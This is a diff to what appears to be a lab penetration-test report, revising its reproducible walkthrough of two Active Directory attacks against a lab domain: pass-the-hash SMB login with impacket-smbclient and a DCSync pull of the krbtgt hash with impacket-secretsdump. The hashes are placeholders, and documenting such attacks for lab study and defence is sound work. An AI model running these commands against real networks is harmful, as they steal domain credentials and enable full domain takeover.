@@ -34,10 +34,10 @@ This report starts from a stolen hash, not a password.
 ## Attack walkthrough (reproducible)
  
 ```bash
-# 1. Pass-the-Hash: authenticate to SMB with the NT hash only, no password
-impacket-smbclient -hashes :<TESTUSER_NT_HASH> lab.local/testuser@192.168.56.10
- 
-# 2. DCSync: pull the krbtgt hash using the Administrator hash (Pass-the-Hash), no password
+# 1. Pass-the-Hash
+impacket-smbclient -hashes :<TESTUSER_NT_HASH> 'lab.local/testuser@192.168.56.10'
+
+# 2. DCSync
 impacket-secretsdump -hashes :<ADMIN_NT_HASH> 'lab.local/Administrator@192.168.56.10' -just-dc-user krbtgt
 ```
  
